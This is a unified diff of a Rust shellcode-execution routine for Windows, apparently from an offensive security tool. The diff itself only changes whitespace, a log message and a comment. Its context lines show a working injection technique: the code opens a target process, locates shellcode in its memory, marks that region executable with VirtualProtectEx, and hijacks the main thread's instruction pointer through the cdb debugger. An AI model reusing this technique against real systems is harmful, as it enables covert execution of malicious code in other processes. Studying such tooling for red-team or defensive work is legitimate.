@@ -31,7 +31,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
             }
         }
     };
-
+    
     println!("[+] OpenProcess OK (handle = {:?})", process_handle);
 
     let bytes_to_copy: usize = shellcode.len().min(16);
@@ -39,6 +39,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
 
     let mut result = find_pattern_in_remote_process(process_handle, &mut signature);
     if result == 0 {
+        
         println!("[-] Signature not found, retrying with full shellcode");
         unsafe { Sleep(1000) };
         result = find_pattern_in_remote_process(process_handle, shellcode);
@@ -51,7 +52,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
 
     let address: *const c_void = result as *const c_void;
     let shellcode_size: usize = shellcode.len();
-
+    
     println!("[+] Shellcode found at address 0x{:x}", result);
 
     let mut mem_info: MEMORY_BASIC_INFORMATION = MEMORY_BASIC_INFORMATION::default();
@@ -66,7 +67,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
     } != 0
     {
         println!(
-            "[+] Region @ {:p}: base={:p} size=0x{:X} state=0x{:X} protect=0x{:X} type=0x{:X}",
+            "[+] Region at {:p}: base={:p} size=0x{:X} state=0x{:X} protect=0x{:X} type=0x{:X}",
             address,
             mem_info.BaseAddress,
             mem_info.RegionSize,
@@ -75,6 +76,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
             mem_info.Type.0
         );
     } else {
+        
         println!(
             "[-] VirtualQueryEx failed: {:?} (continuing anyway)",
             unsafe { GetLastError() }
@@ -82,7 +84,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
     }
 
     let mut old_protection: PAGE_PROTECTION_FLAGS = PAGE_PROTECTION_FLAGS(0);
-
+    
     println!(" \\___Changing Protection....");
     unsafe { Sleep(1000) }
 
@@ -103,7 +105,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
         let _ = unsafe { CloseHandle(process_handle) };
         return false;
     }
-
+    
     println!(
         "[+] VirtualProtectEx OK: 0x{:x} size={}  old=0x{:x} new=0x{:x}\n",
         result, shellcode_size, old_protection.0, PAGE_EXECUTE_READWRITE.0
@@ -113,6 +115,7 @@ pub fn execute_shellcode(process_id: u32, shellcode: &mut Vec<u8>, cdb_path: U16
         eprintln!("[-] Could not find main thread for PID {process_id}");
         return false;
     };
+
     println!("[+] Found main thread ID {main_thread}");
 
     if !change_thread_rip(cdb_path, process_id, main_thread, address as usize, 30000) {
@@ -223,8 +226,7 @@ fn find_pattern_in_remote_process(process_handle: HANDLE, pattern: &mut Vec<u8>)
                         let found = chunk_address - carry + i;
 
                         // A multipage region (the real heap buffer) always beats
-                        // a single-page region (the transient stack copy). Within
-                        // the same class, the largest region wins.
+                        // a single-page region
                         let better = best_addr == 0
                             || (is_multipage && !best_multipage)
                             || (is_multipage == best_multipage && region_size > best_size);
